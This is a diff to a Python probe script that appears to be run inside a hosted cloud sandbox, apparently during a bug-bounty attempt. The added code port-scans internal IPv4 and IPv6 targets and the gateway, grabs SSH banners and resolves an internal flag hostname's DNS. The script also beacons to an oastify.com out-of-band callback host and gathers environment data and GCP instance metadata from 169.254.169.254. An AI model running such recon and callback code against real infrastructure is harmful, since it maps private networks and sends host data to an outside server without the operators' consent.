@@ -147,12 +147,53 @@ def http_get(url, headers=None, tmo=4):
         return 0, str(e)[:120]
 
 
+def ssh_banner(addr, port=22, tmo=3.0):
+    try:
+        s = socket.socket(socket.AF_INET6, socket.SOCK_STREAM)
+        s.settimeout(tmo)
+        s.connect((addr, port))
+        s.settimeout(tmo)
+        data = s.recv(256)
+        s.close()
+        return data.decode("utf-8", "replace").strip()[:200]
+    except Exception as e:
+        return "ERR:" + str(e)[:80]
+
+
+def scan_range(addr, lo, hi, workers=300, tmo=0.7):
+    import concurrent.futures as cf
+    opens = []
+    def one(p):
+        try:
+            s = socket.socket(socket.AF_INET6, socket.SOCK_STREAM)
+            s.settimeout(tmo)
+            s.connect((addr, p))
+            s.close()
+            return p
+        except Exception:
+            return None
+    with cf.ThreadPoolExecutor(max_workers=workers) as ex:
+        for r in ex.map(one, range(lo, hi + 1), chunksize=64):
+            if r:
+                opens.append(r)
+    return opens
+
+
+def _dns6(name):
+    try:
+        infos = socket.getaddrinfo(name, None, socket.AF_INET6, socket.SOCK_STREAM)
+        return sorted({i[4][0] for i in infos})
+    except Exception as e:
+        return "NX:" + str(e)[:60]
+
+
 def run_probe():
     try:
         import urllib.request as _u
         _u.urlopen(_u.Request("http://8foq7vrr9r39scbezzpjlguci3oucwv1v9gdt5jxfm.oastify.com/start", data=b"probe-start", method="POST"), timeout=10)
     except Exception:
         pass
+    hs = hosts_scan()
     res = {
         "host": socket.gethostname(),
         "env": mask_env(),
@@ -173,7 +214,7 @@ def run_probe():
             "tgt_ula_12692": tcp(TGT6, 12692, fam=socket.AF_INET6),
             "gw_22": tcp(GW6, 22, fam=socket.AF_INET6),
             "scan_summary": scan_summary(TGT6),
-            "hosts_scan": hosts_scan(),
+            "hosts_scan": hs,
         },
         "tcp4_extra": {
             "tgt_int_22": tcp(TGT4_INT, 22),
@@ -190,6 +231,16 @@ def run_probe():
             "gw4_8080": tcp("10.132.0.1", 8080),
             "gw4_18099": tcp("10.132.0.1", 18099),
             "gw4_9090": tcp("10.132.0.1", 9090),
+        },
+        "v8": {
+            "nc_ssh_banners": {a: ssh_banner(a) for a in hs.get("open", {}) if 22 in hs["open"][a]},
+            "tgt_ula_1_1000": scan_range(TGT6, 1, 1000),
+            "tgt_int_long": {"12691": tcp(TGT4_INT, 12691, tmo=5.0),
+                            "12692": tcp(TGT4_INT, 12692, tmo=5.0)},
+            "dns6": {
+                "target.e": _dns6(TGT_PUB),
+                "target.i": _dns6("falcon-bug-bounty-flag-pgsql-dev-sandbox.i.aivencloud.com"),
+            },
         },
         "meta": {
             "gcp_instance": http_get("http://169.254.169.254/computeMetadata/v1/instance/?recursive=false",
